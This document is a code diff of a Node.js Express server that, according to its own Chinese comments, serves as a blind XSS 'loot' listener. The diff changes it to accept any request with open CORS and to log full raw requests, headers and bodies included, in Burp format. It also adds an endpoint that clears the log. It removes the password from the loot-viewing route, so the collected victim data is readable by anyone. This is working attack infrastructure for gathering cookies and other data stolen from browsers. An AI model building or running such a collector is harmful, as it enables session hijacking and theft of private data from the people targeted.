@@ -4,43 +4,23 @@ const path = require('path');
 const app = express();
 const PORT = process.env.PORT || 3000;
 
-// 战利品存放的本地文本路径
 const logFilePath = path.join(__dirname, 'bbpos_loot_log.txt');
+
+
+app.use(express.text({ type: '*/*' }));
+app.use(express.json());
+app.use(express.urlencoded({ extended: true }));
+
 
 app.use((req, res, next) => {
     res.header('Access-Control-Allow-Origin', '*');
     res.header('Access-Control-Allow-Headers', '*');
+    res.header('Access-Control-Allow-Methods', '*');
+    if (req.method === 'OPTIONS') return res.sendStatus(200);
     next();
 });
 
-// 核心接收路由
-app.get('/log', (req, res) => {
-    const time = new Date().toLocaleString('zh-CN', { timeZone: 'Asia/Shanghai' });
-    const data = req.query.data || '无数据';
-
-    // 严格按照你要求的极简格式，把接收到的原始数据写在 orgin_data 后面
-    const logContent = `
-========================================
-【盲 XSS 成功触发】
-[时间]: ${time}
-[orgin_data]: ${data}
-========================================\n`;
-
-    // 自动追加写入到本地的 txt 文件中
-    fs.appendFile(logFilePath, logContent, (err) => {
-        if (err) console.error('写入文件失败:', err);
-        else console.log('数据已写入本地文本');
-    });
-
-    res.send('OK');
-});
-
-// 快速查看接口：访问你的域名/view-my-loot?pass=chenghe666
 app.get('/view-my-loot', (req, res) => {
-    if (req.query.pass !== 'chenghe666') { 
-        return res.status(403).send('暗号不对！');
-    }
-
     if (fs.existsSync(logFilePath)) {
         res.setHeader('Content-Type', 'text/plain; charset=utf-8');
         fs.createReadStream(logFilePath).pipe(res);
@@ -49,5 +29,53 @@ app.get('/view-my-loot', (req, res) => {
     }
 });
 
-app.get('/', (req, res) => { res.send('Listener is active.'); });
+
+app.get('/clear', (req, res) => {
+    fs.writeFile(logFilePath, '', (err) => {
+        if (err) {
+            console.error('清空日志失败:', err);
+            return res.status(500).send('清空失败');
+        }
+        res.setHeader('Content-Type', 'text/plain; charset=utf-8');
+        res.send('【系统提示】: 历史记录已全部清空！');
+    });
+});
+
+
+app.all('*', (req, res) => {
+    const time = new Date().toLocaleString('zh-CN', { timeZone: 'Asia/Shanghai' });
+    
+    // 开始人肉拼接标准的 Burp 原始请求头
+    let rawRequest = `${req.method} ${req.url} HTTP/1.1\r\n`;
+    
+    for (const [key, value] of Object.entries(req.headers)) {
+        const formattedKey = key.split('-').map(word => word.charAt(0).toUpperCase() + word.slice(1)).join('-');
+        rawRequest += `${formattedKey}: ${value}\r\n`;
+    }
+    
+    rawRequest += `\r\n`;
+
+    if (req.body) {
+        if (typeof req.body === 'object') {
+            rawRequest += JSON.stringify(req.body, null, 2);
+        } else {
+            rawRequest += req.body;
+        }
+    }
+
+    const logContent = `
+================================================================================
+[request ]
+[时间]: ${time}
+[Raw Request (Burp 格式)]:\n
+${rawRequest}
+================================================================================\n`;
+
+    fs.appendFile(logFilePath, logContent, (err) => {
+        if (err) console.error('写入日志失败:', err);
+    });
+
+    res.send('OK');
+});
+
 app.listen(PORT);
